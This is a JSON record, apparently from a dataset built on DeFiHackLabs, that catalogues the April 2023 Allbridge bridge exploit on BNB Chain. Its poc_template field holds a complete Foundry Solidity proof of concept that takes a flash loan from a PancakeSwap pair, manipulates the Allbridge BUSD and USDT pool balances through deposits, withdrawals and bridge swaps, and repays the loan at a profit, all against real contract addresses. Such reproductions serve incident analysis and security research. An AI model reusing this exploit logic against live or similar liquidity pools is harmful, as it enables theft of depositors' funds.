@@ -1,0 +1,30 @@
+{
+  "id": "defihack_20230401_allbridgeexp",
+  "slug": "allbridgeexp2_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Allbridge_exp2",
+  "attack_date": "2023-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [
+    "bridgeexploit"
+  ],
+  "aliases": [],
+  "description": "Allbridge_exp2 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/peckshield/status/1642356701100916736\n// https://twitter.com/BeosinAlert/status/1642372700726505473\n// @TX\n// https://bscscan.com/tx/0x7ff1364c3b3b296b411965339ed956da5d17058f3164425ce800d64f1aef8210\n// @Summary\n// https://twitter.com/gbaleeeee/status/1642520517788966915\n\ninterface IBridgeSwap {\n    function swap(uint256 amount, bytes32 token, bytes32 receiveToken, address recipient) external;\n}\n\ninterface ISwap {\n    function swap(\n        address fromToken,\n        address toToken,\n        uint256 fromAmount,\n        uint256 minimumToAmount,\n        address to,\n        uint256 deadline\n    ) external;\n}\n\ninterface AllBridgePool {\n    function tokenBalance() external view returns (uint256);\n    function vUsdBalance() external view returns (uint256);\n    function deposit(\n        uint256 amount\n    ) external;\n    function withdraw(\n        uint256 amountLp\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 BUSD = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n    IBridgeSwap BridgeSwap = IBridgeSwap(0x7E6c2522fEE4E74A0182B9C6159048361BC3260A);\n    ISwap Swap = ISwap(0x312Bc7eAAF93f1C60Dc5AfC115FcCDE161055fb0);\n    AllBridgePool USDTPool = AllBridgePool(0xB19Cd6AB3890f18B662904fd7a40C003703d2554);\n    AllBridgePool BUSDPool = AllBridgePool(0x179aaD597399B9ae078acFE2B746C09117799ca0);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x7EFaEf62fDdCCa950418312c6C91Aef321375A00);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 26_982_067);\n        cheats.label(address(BUSD), \"BUSD\");\n        cheats.label(address(USDT), \"USDT\");\n        cheats.label(address(BridgeSwap), \"BridgeSwap\");\n        cheats.label(address(Swap), \"Swap\");\n        cheats.label(address(USDTPool), \"USDTPool\");\n        cheats.label(address(BUSDPool), \"BUSDPool\");\n        cheats.label(address(Pair), \"Pair\");\n    }\n\n    function testExploit() public {\n        Pair.swap(0, 7_500_000 * 1e18, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"Attacker BUSD balance after exploit\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        BUSD.approve(address(Swap), type(uint256).max);\n        USDT.approve(address(Swap), type(uint256).max);\n        BUSD.approve(address(BUSDPool), type(uint256).max);\n        USDT.approve(address(USDTPool), type(uint256).max);\n        Swap.swap(address(BUSD), address(USDT), 2_003_300 * 1e18, 1, address(this), block.timestamp);\n        BUSDPool.deposit(5_000_000 * 1e18); // deposit BUSD to BUSDPool\n        Swap.swap(address(BUSD), address(USDT), 496_700 * 1e18, 1, address(this), block.timestamp);\n        USDTPool.deposit(2_000_000 * 1e18); // deposit USDT to USDTPool\n\n        console.log(\n            \"BUSDPool tokenBalance, BUSDPool vUsdBalance, BUSD/vUSD rate:\",\n            BUSDPool.tokenBalance(),\n            BUSDPool.vUsdBalance(),\n            BUSDPool.tokenBalance() / BUSDPool.vUsdBalance()\n        );\n        bytes32 token = bytes32(uint256(uint160(address(USDT))));\n        bytes32 receiveToken = bytes32(uint256(uint160(address(BUSD))));\n        BridgeSwap.swap(USDT.balanceOf(address(this)), token, receiveToken, address(this)); // BridgeSwap USDT to BUSD\n        console.log(\n            \"BUSDPool tokenBalance, BUSDPool vUsdBalance, vUSD/BUSD rate:\",\n            BUSDPool.tokenBalance(),\n            BUSDPool.vUsdBalance(),\n            BUSDPool.vUsdBalance() / BUSDPool.tokenBalance()\n        );\n\n        BUSDPool.withdraw(4_830_262_616); // Amplify the imbalance of vUSDbalance and tokenbalance in BUSDPool\n        console.log(\n            \"BUSDPool tokenBalance, BUSDPool vUsdBalance, vUSD/BUSD rate:\",\n            BUSDPool.tokenBalance(),\n            BUSDPool.vUsdBalance(),\n            BUSDPool.vUsdBalance() / BUSDPool.tokenBalance()\n        );\n\n        BridgeSwap.swap(40_000 * 1e18, receiveToken, token, address(this)); // BridgeSwap BUSD to USDT\n        console.log(\n            \"BUSDPool tokenBalance, BUSDPool vUsdBalance, vUSD/BUSD rate:\",\n            BUSDPool.tokenBalance(),\n            BUSDPool.vUsdBalance(),\n            BUSDPool.vUsdBalance() / BUSDPool.tokenBalance()\n        );\n        USDTPool.withdraw(1_993_728_530);\n\n        Swap.swap(address(USDT), address(BUSD), USDT.balanceOf(address(this)), 1, address(this), block.timestamp);\n        BUSD.transfer(address(Pair), 7_522_500 * 1e18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-04/Allbridge_exp2.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/gbaleeeee/status/1642520517788966915",
+      "https://bscscan.com/tx/0x7ff1364c3b3b296b411965339ed956da5d17058f3164425ce800d64f1aef8210",
+      "https://twitter.com/BeosinAlert/status/1642372700726505473",
+      "https://twitter.com/peckshield/status/1642356701100916736"
+    ]
+  }
+}
